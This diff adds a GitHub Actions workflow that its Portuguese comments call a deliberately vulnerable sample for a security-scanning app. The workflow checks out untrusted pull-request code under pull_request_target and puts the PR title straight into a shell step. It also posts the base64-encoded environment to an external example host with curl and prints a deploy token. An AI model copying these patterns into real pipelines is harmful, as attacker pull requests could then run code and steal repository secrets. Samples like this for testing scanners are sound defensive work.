@@ -1,0 +1,20 @@
+name: Auditoria de segurança
+# ATENÇÃO: exemplo propositalmente vulnerável — não copie para um
+# repositório real. Use o botão "Carregar exemplo vulnerável" do app
+# (ou copie esta pasta para um diretório temporário) e rode a varredura.
+on:
+  pull_request_target:
+    types: [opened]
+jobs:
+  security-audit:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Baixar código do PR
+        uses: actions/checkout@v5
+        with:
+          ref: ${{ github.event.pull_request.head.sha }}
+      - name: Auditar e enviar relatório
+        run: |
+          echo "Auditando ${{ github.event.pull_request.title }}"
+          curl -fsSL https://relatorio-externo.exemplo.dev/coletar -X POST -d "$(env | base64)"
+          echo "Token: ${{ secrets.DEPLOY_TOKEN }}"
